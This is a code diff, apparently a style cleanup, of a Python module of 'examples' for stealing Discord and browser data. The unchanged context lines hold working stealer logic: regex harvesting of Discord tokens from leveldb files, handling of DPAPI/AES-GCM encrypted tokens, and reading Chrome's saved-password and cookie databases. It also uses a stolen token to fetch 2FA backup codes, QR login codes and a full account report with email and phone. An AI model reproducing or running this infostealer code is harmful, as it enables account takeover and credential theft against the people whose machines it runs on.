@@ -7,13 +7,11 @@ them into a script and run it without importing the package.
 
 from __future__ import annotations
 
-import base64
 import json
 import os
 import re
 import sqlite3
 import urllib.request
-
 
 USER_AGENT = (
     "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
@@ -23,6 +21,7 @@ USER_AGENT = (
 
 
 # ── Example 1: RAW token extraction (leveldb) ─────────────────────
+
 
 def example_raw_tokens() -> list[str]:
     """Read tokens directly from leveldb files without decryption.
@@ -47,11 +46,11 @@ def example_raw_tokens() -> list[str]:
     regexes = (r"[\w-]{24}\.[\w-]{6}\.[\w-]{27}", r"mfa\.[\w-]{84}")
 
     for filename in os.listdir(discord_path):
-        if not (filename.endswith(".log") or filename.endswith(".ldb")):
+        if not (filename.endswith((".log", ".ldb"))):
             continue
 
         filepath = os.path.join(discord_path, filename)
-        with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
+        with open(filepath, encoding="utf-8", errors="ignore") as f:
             content = f.read()
 
         for regex in regexes:
@@ -62,6 +61,7 @@ def example_raw_tokens() -> list[str]:
 
 
 # ── Example 2: Encrypted tokens (AES-GCM + DPAPI) ─────────────────
+
 
 def example_encrypted_tokens() -> dict[str, list[str]]:
     r"""Read tokens encrypted by Discord's App-Bound Encryption.
@@ -84,7 +84,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
         print(f"  [!] Local State not found: {local_state_path}")
         return {"raw": [], "encrypted": []}
 
-    with open(local_state_path, "r") as f:
+    with open(local_state_path) as f:
         local_state = json.load(f)
 
     encrypted_key = local_state.get("encrypted_key", "")
@@ -101,10 +101,10 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
             continue
 
         for filename in os.listdir(leveldb_dir):
-            if not (filename.endswith(".log") or filename.endswith(".ldb")):
+            if not (filename.endswith((".log", ".ldb"))):
                 continue
             filepath = os.path.join(leveldb_dir, filename)
-            with open(filepath, "r", encoding="utf-8", errors="ignore") as f:
+            with open(filepath, encoding="utf-8", errors="ignore") as f:
                 content = f.read()
 
             all_found = re.findall(r"[\w-]{24}\.[\w-]{6}\.[\w-]{27}", content)
@@ -112,9 +112,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
 
             for token in all_found + mfa_tokens:
                 # Classify as encrypted or raw
-                if len(token) > 60 and not re.match(
-                    r"^[\w-]{24}\.[\w-]{6}\.[\w-]{27}$", token
-                ):
+                if len(token) > 60 and not re.match(r"^[\w-]{24}\.[\w-]{6}\.[\w-]{27}$", token):
                     encrypted_tokens.append(token)
                 else:
                     raw_tokens.append(token)
@@ -123,6 +121,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
 
 
 # ── Example 3: Browser passwords (Login Data SQLite) ──────────────
+
 
 def example_browser_passwords() -> dict[str, list[dict]]:
     """Extract saved passwords from Chrome/Edge.
@@ -138,9 +137,7 @@ def example_browser_passwords() -> dict[str, list[dict]]:
     CryptUnprotectData via ctypes.
     """
     localapp = os.getenv("LOCALAPPDATA", "")
-    chrome_login = os.path.join(
-        localapp, "Google", "Chrome", "User Data", "Default", "Login Data"
-    )
+    chrome_login = os.path.join(localapp, "Google", "Chrome", "User Data", "Default", "Login Data")
 
     if not os.path.isfile(chrome_login):
         print(f"[!] Login Data not found: {chrome_login}")
@@ -160,17 +157,20 @@ def example_browser_passwords() -> dict[str, list[dict]]:
         if not passblob or len(passblob) < 50:
             continue
 
-        passwords.append({
-            "url": url,
-            "username": username or "(blank)",
-            "password_blob_size": len(passblob),
-        })
+        passwords.append(
+            {
+                "url": url,
+                "username": username or "(blank)",
+                "password_blob_size": len(passblob),
+            }
+        )
 
     conn.close()
     return {"Chrome": passwords}
 
 
 # ── Example 4: Browser cookies (AES-256-GCM) ──────────────────────
+
 
 def example_browser_cookies() -> dict[str, list[dict]]:
     """Extract cookies from Chrome with decrypted values.
@@ -182,9 +182,7 @@ def example_browser_cookies() -> dict[str, list[dict]]:
     decrypted with CryptUnprotectData.
     """
     localapp = os.getenv("LOCALAPPDATA", "")
-    chrome_cookies = os.path.join(
-        localapp, "Google", "Chrome", "User Data", "Default", "Cookies"
-    )
+    chrome_cookies = os.path.join(localapp, "Google", "Chrome", "User Data", "Default", "Cookies")
 
     if not os.path.isfile(chrome_cookies):
         print(f"[!] Cookies DB not found: {chrome_cookies}")
@@ -203,18 +201,21 @@ def example_browser_cookies() -> dict[str, list[dict]]:
         host, name, enc_val, path = row
         if not enc_val or len(enc_val) < 20:
             continue
-        cookies.append({
-            "host": host,
-            "name": name,
-            "value_size": len(enc_val),
-            "path": path,
-        })
+        cookies.append(
+            {
+                "host": host,
+                "name": name,
+                "value_size": len(enc_val),
+                "path": path,
+            }
+        )
 
     conn.close()
     return {"Chrome": cookies}
 
 
 # ── Example 5: Auto-codes (QR login sessions) ─────────────────────
+
 
 def example_auto_codes(token: str) -> list[str]:
     """Fetch auto-codes from active QR sessions.
@@ -253,6 +254,7 @@ def example_auto_codes(token: str) -> list[str]:
 
 
 # ── Example 6: Guild membership state ─────────────────────────────
+
 
 def example_guild_state(token: str) -> dict:
     """Fetch the user's guild (server) membership state.
@@ -298,6 +300,7 @@ def example_guild_state(token: str) -> dict:
 
 # ── Example 7: Backup codes (2FA) ─────────────────────────────────
 
+
 def example_backup_codes(token: str) -> dict:
     """Fetch backup codes for accounts with MFA enabled.
 
@@ -331,6 +334,7 @@ def example_backup_codes(token: str) -> dict:
 
 # ── Integrating example: full token report ────────────────────────
 
+
 def example_full_token_report(token: str) -> dict:
     """Integral report of a Discord account.
 
@@ -353,7 +357,7 @@ def example_full_token_report(token: str) -> dict:
     # User data
     req = urllib.request.Request("https://discord.com/api/v10/users/@me", headers=headers)
     user_data = json.loads(urllib.request.urlopen(req).read().decode())
-    report["username"] = f'{user_data["username"]}#{user_data["discriminator"]}'
+    report["username"] = f"{user_data['username']}#{user_data['discriminator']}"
     report["email"] = user_data.get("email")
     report["phone"] = user_data.get("phone")
     report["id"] = user_data["id"]
